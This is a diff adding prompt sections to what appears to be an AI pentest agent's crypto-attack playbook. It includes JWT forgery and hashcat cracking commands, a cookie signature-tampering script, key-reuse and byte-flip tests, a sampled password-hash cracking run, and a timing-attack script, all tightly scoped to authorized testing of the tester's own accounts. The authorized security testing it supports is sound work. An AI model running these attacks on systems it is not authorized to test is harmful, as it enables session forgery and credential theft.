@@ -13,6 +13,8 @@ build_builtin_skill_workflow when attack_path_type == "crypto_attack". Because i
 is never run through str.format(), it may contain literal { and } (Python dicts,
 JSON, byte reprs) freely. Do NOT add a .format() call for this constant, and if
 you ever do, double every literal brace first.
+The later constants are parts of their own; CRYPTO_ATTACK_TIMING_COMPARE is the one that goes
+through str.format().
 
 The content is a GENERIC playbook written with NO target knowledge: every value,
 key, endpoint, cookie name, error string, and length below is a placeholder or a
@@ -138,7 +140,7 @@ Decode header + payload first. Then, in order of cheapness:
   (keep the trailing dot), and see if the token is accepted. Naive dispatch-on-alg
   verifiers skip the check entirely.
 - WEAK HS256/384/512 SECRET: crack the HMAC secret offline from a captured token
-  with `hashcat -m 16500 <jwt> <wordlist>` or `john`, or `jwt_tool -C -d <wordlist>`.
+  with `hashcat -m 16500 <jwt> <wordlist>` or `john`, or `jwt_tool <jwt> -C -d <wordlist>`.
   If it cracks, forge ANY claims (role/admin/id) and re-sign with that secret.
 - ALGORITHM CONFUSION (RS256 -> HS256): if the server verifies asymmetrically,
   fetch its PUBLIC key (`/.well-known/jwks.json`, a `/publickey`/cert endpoint, or
@@ -233,4 +235,152 @@ or forged token; and the objective reached (the literal flag / secret, verbatim)
    RSA break, or predictable-token reconstruction - whichever the fingerprint fits.
 4. Classical/encoding layers (Step 10) were ruled out.
 Only after all four, with the evidence logged, may you conclude the crypto is sound.
+"""
+
+
+# =============================================================================
+# TESTS THAT SEND A CHANGED VALUE (exploitation allowed, no stealth mode)
+# =============================================================================
+
+CRYPTO_ATTACK_AUTHENTICITY = r"""
+## IS THE SIGNATURE CHECKED?
+
+For a signed value you send back: cookie, link, token. The task names pages or values: each of them, no other, no crawl. Only your test account's values, on a GET that only shows something. A signed price, order, invitation: never send it.
+
+**Shapes.** Flask `eyJ....time.sig`, Django `value:time:sig`, Express `NAME` + `NAME.sig`, Rails `data--hex`, JWT (Step 6). `s:id.sig`: a random id, nothing to change. `a--b--c`, Laravel's `{"iv","value","mac"}`: encrypted: section STEPS LEFT OUT.
+
+**One harmless field, two marks.** Change it to a value the site itself offers: an unknown word can crash the server. OLD: text only your value brings. NEW: text only the change brings, NOT in what you send, also not decoded. If only `member` has an effect: a private mark of your SECOND account, no other id, never a role.
+
+Sign in ONCE with `execute_curl`, `-c /tmp/cr-RUN-jar` (`RUN`: a random word); Python only reads it:
+```python
+import base64, json, requests, time
+URL, NAME, OLD, NEW = "https://app.example.com/", "prefs", "Welcome back", "Willkommen"
+jar = dict(c[:-1].split("\t")[5:7] for c in open("/tmp/cr-RUN-jar") if c.count("\t") == 6)
+mine = jar.pop(NAME); good, sig = mine.rsplit(".", 1)
+head = good.split(".")[0]      # a JWT: [1]
+data = json.loads(base64.urlsafe_b64decode(head + "==")); data["lang"] = "de"
+new = good.replace(head, base64.urlsafe_b64encode(json.dumps(data).encode()).decode().rstrip("="), 1)
+flip = ("1" if sig[0] == "0" else "0") + sig[1:]
+for name, v in (("good", mine), ("nothing", ""), ("flipped", good + "." + flip), ("changed", new + "." + sig), ("good again", mine)):
+    r = requests.get(URL, cookies={**jar, NAME: v} if v else jar, allow_redirects=False, timeout=15)
+    print(name, r.status_code, "OLD", OLD in r.text, "NEW", NEW in r.text); time.sleep(1)
+    if r.status_code > 499: break
+```
+- `good` without OLD, NEW in `good`, `nothing` or `flipped`, both in `good again`: wrong marks. `nothing` with OLD: not needed, or a cache.
+- Else NEW in `changed` or `unsigned`: **proven: this value is done, on to the next named one.** No second field, no role, staff, admin or other account (your second one neither) "to show the impact": the finding says "also holds `role`, not tried".
+- OLD in `flipped`, no NEW: a lead, try another harmless field. Neither: it checks, also with a 200.
+- No signature: add `("unsigned", new)` only when you know it is not Node: another length can end Node for all. Else "not tested".
+- `good again` with NEW, no OLD: stored, proven too, put it back. Neither: session closed.
+
+A link: also the expiry alone, in the past, then one hour later. OLD only for the second, `flipped` refused: proven, the expiry is not signed; link done.
+"""
+
+
+CRYPTO_ATTACK_KEY_REUSE = r"""
+## ONE KEY, TWO ENVIRONMENTS
+
+Only environments the user names. Stop at a pair's first proof.
+1. You hold a key: sign the text of your OWN production value with it, offline. The same signature: proven. Sign nothing else.
+2. Both `jwks.json` hold the same `n` or `x`: proven. The same `kid`: nothing. One sign-in provider behind both: normal.
+3. Both sign one text without a time (`lang=en`) alike, no plain MD5, SHA-1, SHA-256 of it: proven.
+4. A value staging signed for you, on production, a GET of your own profile. Compare the ids first: user 57 there can be a stranger. Not yours in both: not tested. One request each, accepted = your data, not a 200: production's value, none, A: staging's with a flipped signature, B: staging's. Only the first and B accepted: the same key, open nothing else with it. A too: production checks nothing. Else: not shown.
+"""
+
+
+CRYPTO_ATTACK_SPEC_GAPS = r"""
+## STEPS LEFT OUT
+
+For the app's own tokens, not a sign-in provider's.
+| Step | Your own value | Proven |
+|---|---|---|
+| expiry | alone, 6 minutes after `exp` (over 30 away: not tested) | your data. Then flipped, none: refused |
+| audience | service 1's token (`aud` names only that) at service 2 | your data. Then flipped: refused |
+| ciphertext integrity | XOR 1 into ONE character of your own display name, never of a login, id or role (CBC: first block only, in the IV), and not when a `mac` or `tag` stands beside it. Predict it: `Tina` becomes `Uina` | exactly that |
+| fresh nonce | how the app encrypted 5 texts of yours (`aaaaaaaa`, `bbbbbbbb`...) | for two of them C1 XOR C2 = P1 XOR P2 over 8 bytes that all differ |
+
+Never flip a byte you cannot read. At most 4 flips. No `exp`: a lead. Proven: no role, no forged token next.
+"""
+
+
+# =============================================================================
+# PASSWORD HASHES (reads what is there, sends nothing; the sample needs ROE_SENSITIVE_DATA_HANDLING)
+# =============================================================================
+
+CRYPTO_ATTACK_HASH_POLICY = r"""
+## PASSWORD HASHES
+
+For a hash you already hold; send nothing to get more. Use that of your OWN test account; of other rows count shapes only.
+- **Scheme, cost:** `hashcat --identify /tmp/cr-RUN-hash` knows the modern ones; delete the file.
+- **Bare hex:** compute MD5, SHA-1, SHA-256, SHA-512 of your password with the row's salt, name, id in front, behind, as HMAC key. Equal: proven.
+- **Salt:** two own accounts, one password, one hash: none (CWE-759). A name, id or time: predictable (CWE-760).
+- **Too fast (CWE-916):** a bare digest you recomputed (PBKDF2 can look like one); bcrypt under 10; PBKDF2 under 600,000 (SHA-256), 220,000 (SHA-512), 1,400,000 (SHA-1); Argon2id under 19 MiB, t=2; scrypt under N=2^17, r=8, p=1. OWASP lists equal pairs.
+Never a hash or password in a finding.
+"""
+
+
+CRYPTO_ATTACK_HASH_SAMPLE = r"""
+## A SAMPLE OF REAL HASHES (allowed for this project)
+
+Shows how many fall to common words, not which. Once per source and scheme: 20 random hashes without names, 1,000 words, 4 minutes. `/tmp/cr-RUN-all` holds one hash per line, MODE is the number `hashcat --identify` gives for the scheme you proved (it lists several), WORDS is `/opt/wordlists/creds/passwords/sl-10k-most-common.txt`: most others are shorter or not in order.
+```bash
+cd /tmp; shuf -n 20 cr-RUN-all > cr-RUN-20; head -n 1000 WORDS > cr-RUN-w; : > cr-RUN-hit
+hashcat -m MODE -a 0 --potfile-disable --quiet --runtime 240 --outfile-format 1 -o cr-RUN-hit cr-RUN-20 cr-RUN-w > cr-RUN-log 2>&1; end=$?
+echo "fell: $(sort -u cr-RUN-hit | wc -l) of $(sort -u cr-RUN-20 | wc -l), end $end"; rm -f cr-RUN-all cr-RUN-20 cr-RUN-hit cr-RUN-w cr-RUN-log
+```
+End 0 or 1: all words were tried. 4: the time was over, say so. Anything else: no result. 0 fell: run it once more with only your own account's hash in `cr-RUN-all` (the command deletes it) and, as WORDS, your own password in `/tmp/cr-RUN-own`. 0 again: the wrong MODE, no result. No own hash: no result. `--outfile-format 1` writes the hash, never the word: keep it. No `john`, no `--show`: both print passwords. No second list, no rules, no longer run. Never try a word on a login, never tell the user whose hash fell. Write only "N of 20 fell to the 1,000 most common words".
+"""
+
+
+# =============================================================================
+# TIMING (a template: str.format puts the pause in, so every other brace is doubled)
+# =============================================================================
+
+CRYPTO_ATTACK_TIMING_COMPARE = r"""
+## DOES THE COMPARISON STOP AT THE FIRST WRONG CHARACTER?
+
+Only when the user asks or the code compares in a slow loop. A plain `==` costs about 5 nanoseconds per character, and no test over HTTP shows that: this one needs 20 microseconds on a quiet line, 100 on a busy one. No rise means "not measurable here", never "constant time".
+
+Only with your OWN signed value or API key. Never a password, a one-time code or a reset link: there each try is a guess. At most 2,000 requests a place, {crypto_pause} seconds apart.
+```python
+import json, os, random, requests, string, time
+URL, NAME, FILE, HEX = "https://app.example.com/", "prefs", "/tmp/cr-RUN-times", "0123456789abcdef"
+good, sig = next(c.split("\t")[6].strip() for c in open("/tmp/cr-RUN-jar") if "\t" + NAME + "\t" in c).rsplit(".", 1)
+abc = HEX if set(sig) <= set(HEX) else string.ascii_letters + string.digits
+WHERE = {{"first": 0, "again": 0, "middle": len(sig) // 2, "late": len(sig) - 3}}
+def ask(p):      # right up to p, then random: no cache knows it
+    bad = sig[:p] + random.choice([c for c in abc if c != sig[p]]) + "".join(random.choices(abc, k=len(sig) - p - 1))
+    s.cookies.clear(); return s.get(URL, cookies={{NAME: good + "." + bad}}, allow_redirects=False, timeout=15)
+def gap(a, b, part):      # microseconds: low end, median, high end
+    d = sorted(r[a] - r[b] for r in part); n = len(d); k = int(n / 2 - n ** .5); return [round(d[i]) for i in (k, n // 2, n - 1 - k)]
+def rises(part):
+    e, m, l = (gap(*pair, part) for pair in PAIRS); return m[0] > 0 and l[0] > 0 and 4 * abs(e[1]) < min(m[1], l[1])
+def over(): return len(rows) >= 490 or len(rows) >= 100 and gap("late", "first", rows)[0] <= 0
+PAIRS = ("again", "first"), ("middle", "first"), ("late", "middle")
+rows = json.load(open(FILE)) if os.path.exists(FILE) else []
+s, end = requests.Session(), time.time() + 90; code = ask(0).status_code
+while not over() and time.time() < end:
+    row = {{}}
+    for k in random.sample(list(WHERE), 4):
+        time.sleep({crypto_pause}); r = ask(WHERE[k]); row[k] = r.elapsed.total_seconds() * 1e6
+        if r.status_code != code or code == 429 or code > 499: raise SystemExit(f"stop: {{r.status_code}} after {{code}}")
+    rows.append(row); json.dump(rows, open(FILE, "w"))
+half = len(rows) // 2
+for pair in PAIRS: print(*pair, gap(*pair, rows[:half]), gap(*pair, rows[half:]))
+print(len(rows), "rounds.", "finished:" if over() else "run it again:", "RISES" if len(rows) >= 490 and rises(rows[:half]) and rises(rows[half:]) else "no steady rise")
+```
+- Run it again until it says "finished"; next place: another `FILE` (`/tmp/cr-RUN-2`), else it reads these numbers. `stop:` or an error: over, no finding, no second try.
+- RISES needs both halves: later wrong is slower, half-way lies between, the two equal groups differ by under a quarter of that. One step is a lookup by the first characters: no flaw.
+- RISES: low, "other", CWE-208, confidence 75, with the numbers. All else: no finding. Never go on to recover a character.
+"""
+
+
+# =============================================================================
+# RECORDING, for all sections above
+# =============================================================================
+
+CRYPTO_ATTACK_RECORD = r"""
+## WHAT COUNTS
+
+For these tests only: **a proof closes its place** (page, cookie, link), not the task: every other place or question it names gets its own test and controls, no unnamed one. Then your answer, a line per place, also after an unproductive streak. No abandonment gate, nothing more "to validate the impact". An attack of Steps 3 to 9 keeps its own rules and report. One request per second (timing: its pause), at most 3 places if none is named. A 5xx or no answer to a changed value: send no other anywhere. The site stays away: tell the user at once. A status, a length, an echo: a lead, "suspected" in your answer. Proven WITH its control: one `chain_findings` entry in that response: `finding_type: "vulnerability_confirmed"`, confidence 90, `url`, `parameter`, what each request showed. `weakness` and severity by what the value HOLDS, not what you opened: an account or a role "auth_bypass", high, also in a JWT; a language "other", low. CWE: signature 347, key 653, expiry 1469, audience 346, ciphertext 649, nonce 323.
+Of a token or key write 8 characters of its SHA-256. Scripts hold keys: `filename` `cr-RUN-1`. At the end delete `/tmp/cr-RUN-*`.
 """
